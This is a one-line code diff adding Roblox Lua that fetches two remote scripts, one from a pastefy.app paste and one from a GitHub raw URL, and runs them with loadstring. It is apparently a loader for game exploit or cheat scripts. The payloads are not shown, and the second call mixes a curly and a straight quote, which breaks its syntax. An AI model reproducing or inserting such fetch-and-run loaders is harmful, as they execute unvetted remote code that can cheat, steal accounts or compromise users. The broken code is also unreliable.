@@ -1,0 +1,1 @@
+task.spawn(function()loadstring(game:HttpGet("https://pastefy.app/TtRR4NsO/raw"))()end)loadstring(game:HttpGet(“https://raw.githubusercontent.com/veryimportantrr/x-scripts/refs/heads/main/script.lua"))()
